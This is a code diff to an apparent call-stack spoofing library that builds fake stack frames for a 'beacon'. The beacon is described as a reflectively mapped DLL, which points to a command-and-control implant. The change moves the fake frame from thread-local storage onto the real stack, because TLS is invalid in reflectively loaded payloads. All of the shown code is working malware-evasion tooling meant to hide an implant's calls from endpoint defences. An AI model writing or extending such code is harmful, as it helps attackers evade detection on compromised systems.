@@ -2,9 +2,15 @@
 #include <stackspoof/spoof_config.h>
 #include <stackspoof/anchor_cache.h>
 
-static __thread uint8_t g_fake_stack[SPOOF_FAKE_STACK_SIZE]
-    __attribute__((aligned(16)));
+#if defined(_MSC_VER)
+#  include <intrin.h>
+#endif
 
+/* The fake frame is carved out of THIS thread's real stack just below the
+ * current frame. This deliberately avoids a thread-local buffer: the beacon is
+ * normally a *reflectively mapped* DLL, where the loader never initialises the
+ * TLS directory, so `__declspec(thread)` / `__thread` storage would be invalid. */
+#define SPOOF_FAKE_STACK_MARGIN  0x2000u   /* 8 KiB below current RSP */
 
 typedef void (*asm_proxy_fn_t)(
     SpoofContext*,
@@ -19,6 +25,16 @@ typedef void (*asm_proxy_fn_t)(
 /* Forward declaration — implemented in asm/proxy_trampoline.asm. */
 extern void asm_proxy(void);
 
+static uintptr_t spoof_current_sp(void) {
+#if defined(_MSC_VER)
+    return (uintptr_t)_AddressOfReturnAddress();
+#else
+    uintptr_t sp;
+    __asm__ volatile("mov %%rsp, %0" : "=r"(sp));
+    return sp;
+#endif
+}
+
 static spoof_status_t build_context(SpoofContext* ctx,
                                     const anchor_cache_entry_t* cache,
                                     uint32_t arg_count) {
@@ -32,19 +48,13 @@ static spoof_status_t build_context(SpoofContext* ctx,
         return SPOOF_ERR_FAKE_STACK_TOO_SMALL;
     }
 
-    /* Align the buffer start to 16, then compute top. */
-    uintptr_t buf = (uintptr_t)g_fake_stack;
-    buf = (buf + 15) & ~(uintptr_t)15;
+    /* Carve the fake frame out of the real stack, SPOOF_FAKE_STACK_MARGIN
+     * bytes below the current RSP, 16-byte aligned. */
+    uintptr_t sp  = spoof_current_sp();
+    uintptr_t top = (sp - SPOOF_FAKE_STACK_MARGIN) & ~(uintptr_t)15;
 
-    /* We want fake_top such that:
-     *   - fake_top is 16-byte aligned
-     *   - fake_top + need_above <= buf + SPOOF_FAKE_STACK_SIZE
-     */
-    uintptr_t end = buf + SPOOF_FAKE_STACK_SIZE;
-    uintptr_t top = (end - need_above) & ~(uintptr_t)15;
-
-    if (top <= buf) {
-        /* Buffer too small — should not happen given the check above. */
+    if (top >= sp || top + need_above >= sp) {
+        /* Should never happen: margin is far larger than need_above. */
         return SPOOF_ERR_FAKE_STACK_TOO_SMALL;
     }
 
